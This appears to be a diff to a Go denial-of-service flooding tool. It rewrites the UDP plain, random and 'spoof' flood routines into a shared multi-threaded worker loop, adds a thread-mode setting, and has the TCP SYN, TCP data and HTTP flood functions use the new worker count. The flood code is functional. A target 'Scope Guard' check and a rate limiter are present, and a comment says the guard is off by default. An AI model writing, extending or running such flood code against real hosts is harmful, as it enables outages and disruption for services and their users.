@@ -59,9 +59,10 @@ type AttackStats struct {
 
 // Config settings
 type Config struct {
-	ProxyList         []Proxy  `json:"proxies"`
-	AttackTimeout     int      `json:"attack_timeout"`
-	ThreadCount       int      `json:"thread_count"`
+	ProxyList          []Proxy  `json:"proxies"`
+	AttackTimeout      int      `json:"attack_timeout"`
+	MultiThreadEnabled bool     `json:"multi_thread_enabled"`
+	ThreadCount        int      `json:"thread_count"`
 	PacketSize        int      `json:"packet_size"`
 	AutoRefresh       bool     `json:"auto_refresh"`
 	SaveLogs          bool     `json:"save_logs"`
@@ -246,8 +247,9 @@ func loadConfig(filename string) error {
 	if !Exists(filename) {
 		// Create default config (ScopeGuardEnabled is false by default)
 		config = Config{
-			AttackTimeout:     60,
-			ThreadCount:       10,
+			AttackTimeout:      60,
+			MultiThreadEnabled: false,
+			ThreadCount:        10,
 			PacketSize:        1024,
 			AutoRefresh:       true,
 			SaveLogs:          true,
@@ -381,131 +383,19 @@ func generateRandomIP() string {
 // ============ FLOOD METHODS ============
 
 // UDP flood with fixed payload
-func udpPlainFlood(ip string, port int, duration int, packetSize int) {
-	if ok, reason := isTargetAllowed(ip); !ok {
-		errorMsg(fmt.Sprintf("Scope Guard blocked %s: %s", ip, reason))
-		return
+// getWorkerCount returns 1 in single-thread mode, or config.ThreadCount when multi-threading is enabled.
+func getWorkerCount() int {
+	if !config.MultiThreadEnabled {
+		return 1
 	}
-	addr := net.JoinHostPort(ip, strconv.Itoa(port))
-	udpAddr, err := net.ResolveUDPAddr("udp", addr)
-	if err != nil {
-		errorMsg(fmt.Sprintf("Invalid UDP target %s: %v", addr, err))
-		return
+	if config.ThreadCount <= 0 {
+		return 10
 	}
-	conn, err := net.DialUDP("udp", nil, udpAddr)
-	if err != nil {
-		errorMsg(fmt.Sprintf("UDP connection failed: %v", err))
-		return
-	}
-	defer conn.Close()
-
-	payload := make([]byte, packetSize)
-	for i := range payload {
-		payload[i] = 'A'
-	}
-
-	ctx, cancel := startTestContext(addr, "udp-plain", duration)
-	defer cancel()
-	rl := NewRateLimiter(config.RateLimitRPS, config.RampUpSeconds)
-	var packetCount int64 = 0
-
-	info(fmt.Sprintf("UDP Plain flood started: %s:%d, Packet size: %d bytes, Duration: %d seconds", ip, port, packetSize, duration))
-	addResult(fmt.Sprintf("UDP Plain flood started: %s:%d", ip, port))
-
-	for ctx.Err() == nil && !isStopped() {
-		pauseMutex.Lock()
-		if pauseAttack {
-			pauseMutex.Unlock()
-			time.Sleep(500 * time.Millisecond)
-			continue
-		}
-		pauseMutex.Unlock()
-
-		if !rl.Wait(ctx) {
-			break
-		}
-
-		t0 := time.Now()
-		_, err := conn.Write(payload)
-		recordLatency(time.Since(t0))
-		if err != nil {
-			atomic.AddInt64(&attackStats.Errors, 1)
-			atomic.AddInt64(&liveMetrics.Errors, 1)
-			break
-		}
-		atomic.AddInt64(&packetCount, 1)
-		updateStats(1, int64(packetSize))
-	}
-
-	snap := finishLiveMetrics()
-	success(fmt.Sprintf("UDP Plain flood finished! Total packets: %d", atomic.LoadInt64(&packetCount)))
-	printMetricsSummary(snap)
-	addResult(fmt.Sprintf("UDP Plain flood finished: %d packets", packetCount))
+	return config.ThreadCount
 }
 
-// UDP flood with random payload
-func udpRandomFlood(ip string, port int, duration int, packetSize int) {
-	if ok, reason := isTargetAllowed(ip); !ok {
-		errorMsg(fmt.Sprintf("Scope Guard blocked %s: %s", ip, reason))
-		return
-	}
-	addr := net.JoinHostPort(ip, strconv.Itoa(port))
-	udpAddr, err := net.ResolveUDPAddr("udp", addr)
-	if err != nil {
-		errorMsg(fmt.Sprintf("Invalid UDP target %s: %v", addr, err))
-		return
-	}
-	conn, err := net.DialUDP("udp", nil, udpAddr)
-	if err != nil {
-		errorMsg(fmt.Sprintf("UDP connection failed: %v", err))
-		return
-	}
-	defer conn.Close()
-
-	ctx, cancel := startTestContext(addr, "udp-random", duration)
-	defer cancel()
-	rl := NewRateLimiter(config.RateLimitRPS, config.RampUpSeconds)
-	var packetCount int64 = 0
-
-	info(fmt.Sprintf("UDP Random flood started: %s:%d, Packet size: %d bytes, Duration: %d seconds", ip, port, packetSize, duration))
-	addResult(fmt.Sprintf("UDP Random flood started: %s:%d", ip, port))
-
-	for ctx.Err() == nil && !isStopped() {
-		pauseMutex.Lock()
-		if pauseAttack {
-			pauseMutex.Unlock()
-			time.Sleep(500 * time.Millisecond)
-			continue
-		}
-		pauseMutex.Unlock()
-
-		if !rl.Wait(ctx) {
-			break
-		}
-
-		payload := make([]byte, packetSize)
-		rand.Read(payload)
-
-		t0 := time.Now()
-		_, err := conn.Write(payload)
-		recordLatency(time.Since(t0))
-		if err != nil {
-			atomic.AddInt64(&attackStats.Errors, 1)
-			atomic.AddInt64(&liveMetrics.Errors, 1)
-			break
-		}
-		atomic.AddInt64(&packetCount, 1)
-		updateStats(1, int64(packetSize))
-	}
-
-	snap := finishLiveMetrics()
-	success(fmt.Sprintf("UDP Random flood finished! Total packets: %d", atomic.LoadInt64(&packetCount)))
-	printMetricsSummary(snap)
-	addResult(fmt.Sprintf("UDP Random flood finished: %d packets", packetCount))
-}
-
-// UDP flood with randomized payload per packet
-func udpSpoofFlood(ip string, port int, duration int, packetSize int) {
+// runUDPFloodWorkers runs a multi-threaded UDP flood loop across getWorkerCount() workers.
+func runUDPFloodWorkers(ip string, port int, duration int, packetSize int, methodName string, label string, perPacketDial bool, randomPayload bool) {
 	if ok, reason := isTargetAllowed(ip); !ok {
 		errorMsg(fmt.Sprintf("Scope Guard blocked %s: %s", ip, reason))
 		return
@@ -514,53 +404,131 @@ func udpSpoofFlood(ip string, port int, duration int, packetSize int) {
 		packetSize = 1024
 	}
 	addr := net.JoinHostPort(ip, strconv.Itoa(port))
-	ctx, cancel := startTestContext(addr, "udp-spoof", duration)
-	defer cancel()
-	rl := NewRateLimiter(config.RateLimitRPS, config.RampUpSeconds)
-
-	info(fmt.Sprintf("UDP Spoof flood started: %s, Duration: %d seconds", addr, duration))
-	addResult(fmt.Sprintf("UDP Spoof flood started: %s", addr))
-
-	var packetCount int64 = 0
-	for ctx.Err() == nil && !isStopped() {
-		pauseMutex.Lock()
-		if pauseAttack {
-			pauseMutex.Unlock()
-			time.Sleep(500 * time.Millisecond)
-			continue
-		}
-		pauseMutex.Unlock()
-
-		if !rl.Wait(ctx) {
-			break
-		}
-
-		t0 := time.Now()
-		conn, err := net.DialTimeout("udp", addr, 1*time.Second)
-		if err == nil {
-			payload := make([]byte, packetSize)
-			_, _ = rand.Read(payload)
-			_, werr := conn.Write(payload)
-			conn.Close()
-			recordLatency(time.Since(t0))
-			if werr == nil {
-				atomic.AddInt64(&packetCount, 1)
-				updateStats(1, int64(packetSize))
-			} else {
-				atomic.AddInt64(&attackStats.Errors, 1)
-				atomic.AddInt64(&liveMetrics.Errors, 1)
-			}
-		} else {
-			recordLatency(time.Since(t0))
-			atomic.AddInt64(&attackStats.Errors, 1)
-			atomic.AddInt64(&liveMetrics.Errors, 1)
+	var udpAddr *net.UDPAddr
+	if !perPacketDial {
+		var err error
+		udpAddr, err = net.ResolveUDPAddr("udp", addr)
+		if err != nil {
+			errorMsg(fmt.Sprintf("Invalid UDP target %s: %v", addr, err))
+			return
 		}
 	}
 
+	var plainPayload []byte
+	if !randomPayload {
+		plainPayload = make([]byte, packetSize)
+		for i := range plainPayload {
+			plainPayload[i] = 'A'
+		}
+	}
+
+	workerCount := getWorkerCount()
+
+	ctx, cancel := startTestContext(addr, methodName, duration)
+	defer cancel()
+	rl := NewRateLimiter(config.RateLimitRPS, config.RampUpSeconds)
+	var packetCount int64
+
+	info(fmt.Sprintf("%s started: %s:%d, Packet size: %d bytes, Threads: %d, Duration: %d seconds",
+		label, ip, port, packetSize, workerCount, duration))
+	addResult(fmt.Sprintf("%s started: %s:%d (threads: %d)", label, ip, port, workerCount))
+
+	var wg sync.WaitGroup
+	for i := 0; i < workerCount; i++ {
+		wg.Add(1)
+		go func() {
+			defer wg.Done()
+
+			var sharedConn *net.UDPConn
+			if !perPacketDial {
+				var err error
+				sharedConn, err = net.DialUDP("udp", nil, udpAddr)
+				if err != nil {
+					atomic.AddInt64(&attackStats.Errors, 1)
+					atomic.AddInt64(&liveMetrics.Errors, 1)
+					return
+				}
+				defer sharedConn.Close()
+			}
+
+			var localRandBuf []byte
+			if randomPayload {
+				localRandBuf = make([]byte, packetSize)
+			}
+
+			for ctx.Err() == nil && !isStopped() {
+				pauseMutex.Lock()
+				if pauseAttack {
+					pauseMutex.Unlock()
+					time.Sleep(500 * time.Millisecond)
+					continue
+				}
+				pauseMutex.Unlock()
+
+				if !rl.Wait(ctx) {
+					break
+				}
+
+				payload := plainPayload
+				if randomPayload {
+					_, _ = rand.Read(localRandBuf)
+					payload = localRandBuf
+				}
+
+				t0 := time.Now()
+				if perPacketDial {
+					conn, err := net.DialTimeout("udp", addr, 1*time.Second)
+					if err != nil {
+						recordLatency(time.Since(t0))
+						atomic.AddInt64(&attackStats.Errors, 1)
+						atomic.AddInt64(&liveMetrics.Errors, 1)
+						continue
+					}
+					_, werr := conn.Write(payload)
+					conn.Close()
+					recordLatency(time.Since(t0))
+					if werr != nil {
+						atomic.AddInt64(&attackStats.Errors, 1)
+						atomic.AddInt64(&liveMetrics.Errors, 1)
+						continue
+					}
+				} else {
+					_, err := sharedConn.Write(payload)
+					recordLatency(time.Since(t0))
+					if err != nil {
+						atomic.AddInt64(&attackStats.Errors, 1)
+						atomic.AddInt64(&liveMetrics.Errors, 1)
+						break
+					}
+				}
+
+				atomic.AddInt64(&packetCount, 1)
+				updateStats(1, int64(packetSize))
+			}
+		}()
+	}
+
+	wg.Wait()
+	total := atomic.LoadInt64(&packetCount)
 	snap := finishLiveMetrics()
-	success(fmt.Sprintf("UDP Spoof flood finished! Total packets: %d", atomic.LoadInt64(&packetCount)))
+	success(fmt.Sprintf("%s finished! Total packets: %d", label, total))
 	printMetricsSummary(snap)
-	addResult(fmt.Sprintf("UDP Spoof flood finished: %d packets", atomic.LoadInt64(&packetCount)))
+	addResult(fmt.Sprintf("%s finished: %d packets", label, total))
+}
+
+// UDP flood with plain payload (multi-threaded)
+func udpPlainFlood(ip string, port int, duration int, packetSize int) {
+	runUDPFloodWorkers(ip, port, duration, packetSize, "udp-plain", "UDP Plain flood", false, false)
+}
+
+// UDP flood with random payload (multi-threaded)
+func udpRandomFlood(ip string, port int, duration int, packetSize int) {
+	runUDPFloodWorkers(ip, port, duration, packetSize, "udp-random", "UDP Random flood", false, true)
+}
+
+// UDP flood with randomized payload per packet (multi-threaded)
+func udpSpoofFlood(ip string, port int, duration int, packetSize int) {
+	runUDPFloodWorkers(ip, port, duration, packetSize, "udp-spoof", "UDP Spoof flood", true, true)
 }
 
 // TCP SYN flood single thread
@@ -626,10 +594,7 @@ func tcpSynFloodMulti(ip string, port int, duration int) {
 	info(fmt.Sprintf("TCP SYN flood (Multi-threaded) started: %s:%d, Duration: %d seconds", ip, port, duration))
 	addResult(fmt.Sprintf("TCP SYN flood (Multi) started: %s:%d", ip, port))
 
-	workerCount := config.ThreadCount
-	if workerCount <= 0 {
-		workerCount = 1
-	}
+	workerCount := getWorkerCount()
 	for i := 0; i < workerCount; i++ {
 		wg.Add(1)
 		go func() {
@@ -741,10 +706,7 @@ func tcpDataFloodMulti(ip string, port int, duration int, packetSize int) {
 	info(fmt.Sprintf("TCP Data flood (Multi-threaded) started: %s:%d, Packet size: %d bytes, Duration: %d seconds", ip, port, packetSize, duration))
 	addResult(fmt.Sprintf("TCP Data flood (Multi) started: %s:%d", ip, port))
 
-	workerCount := config.ThreadCount
-	if workerCount <= 0 {
-		workerCount = 1
-	}
+	workerCount := getWorkerCount()
 	for i := 0; i < workerCount; i++ {
 		wg.Add(1)
 		go func() {
@@ -938,10 +900,7 @@ func httpFlood(urlStr string, duration int) {
 	}
 	addResult(fmt.Sprintf("HTTP %s flood started: %s", httpMethod, urlStr))
 
-	workerCount := config.ThreadCount
-	if workerCount <= 0 {
-		workerCount = 1
-	}
+	workerCount := getWorkerCount()
 	sharedClient := getHTTPClient()
 	useProxyPool := isProxyEnabled()
 	for i := 0; i < workerCount; i++ {
@@ -1792,8 +1751,12 @@ func configureHeadersAndPathsMenu() {
 }
 
 func configureSettings() {
+	modeLabel := "Single-Thread (1)"
+	if config.MultiThreadEnabled {
+		modeLabel = fmt.Sprintf("Multi-Thread (%d threads)", getWorkerCount())
+	}
 	printColor(colorYellow, fmt.Sprintf("\n⚙️ Configuration Settings (Active: %s):\n", activeConfigPath))
-	printColor(colorYellow, fmt.Sprintf("1. Thread Count (current: %d)\n", config.ThreadCount))
+	printColor(colorYellow, fmt.Sprintf("1. Thread Mode (current: %s)\n", modeLabel))
 	printColor(colorYellow, fmt.Sprintf("2. Auto Refresh / Live Dashboard (current: %t)\n", config.AutoRefresh))
 	printColor(colorYellow, fmt.Sprintf("3. Save Logs (current: %t)\n", config.SaveLogs))
 	printColor(colorYellow, fmt.Sprintf("4. Max Subnet Threads (current: %d)\n", config.MaxSubnetThreads))
@@ -1809,10 +1772,19 @@ func configureSettings() {
 
 	switch choice {
 	case 1:
-		newThreads := validateInt("New thread count (1-100): ", 1, 100)
-		config.ThreadCount = newThreads
-		saveConfig(activeConfigPath)
-		success(fmt.Sprintf("Thread count updated: %d", newThreads))
+		printColor(colorYellow, "1. Single Thread (default)\n2. Multi Thread (custom thread count)\n")
+		tChoice := validateInt("Choice (1-2): ", 1, 2)
+		if tChoice == 1 {
+			config.MultiThreadEnabled = false
+			saveConfig(activeConfigPath)
+			success("Thread mode updated: Single-Thread (1 worker)")
+		} else {
+			newThreads := validateInt("New thread count (2-100): ", 2, 100)
+			config.MultiThreadEnabled = true
+			config.ThreadCount = newThreads
+			saveConfig(activeConfigPath)
+			success(fmt.Sprintf("Multi-Thread enabled with %d threads", newThreads))
+		}
 
 	case 2:
 		config.AutoRefresh = !config.AutoRefresh
@@ -1865,8 +1837,9 @@ func configureSettings() {
 
 	case 11:
 		config = Config{
-			AttackTimeout:     60,
-			ThreadCount:       10,
+			AttackTimeout:      60,
+			MultiThreadEnabled: false,
+			ThreadCount:        10,
 			PacketSize:        1024,
 			AutoRefresh:       true,
 			SaveLogs:          true,
